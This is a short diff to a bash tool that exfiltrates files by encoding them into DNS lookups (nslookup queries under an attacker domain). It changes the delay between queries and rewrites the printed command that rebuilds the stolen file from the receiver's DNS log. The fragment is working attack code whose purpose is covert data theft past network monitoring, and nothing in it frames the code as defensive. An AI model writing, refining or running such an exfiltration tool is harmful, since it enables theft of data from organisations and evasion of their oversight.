@@ -83,10 +83,10 @@ for ((seq = 0; seq < total; seq++)); do
         nslookup "$label" &>/dev/null || true
     fi
 
-    [[ "$DELAY" -gt 0 ]] && sleep "$DELAY"
+    sleep "$DELAY"
 done
 
 printf "\r%-60s\r" ""
 echo -e "${GREEN}[+] Exfiltration complete — $total queries sent${RESET}"
 echo -e "${YELLOW}[*] Reassemble on receiver:${RESET}"
-echo -e "    grep '$DOMAIN' dns.log | grep -oP '^[^.]+' | sort -t- -k1,1n | tr -d '\\n' | tr -- '-_' '+/' | base64 -d > recovered_file"
+echo -e "    grep '$DOMAIN' dns.log | grep -oP '[^ ]+\\.${DOMAIN//./\\\\.}' | sort -t. -k2 -n | grep -oP '^[^.]+' | tr -d '\\n' | tr -- '-_' '+/' | base64 -d > recovered_file"
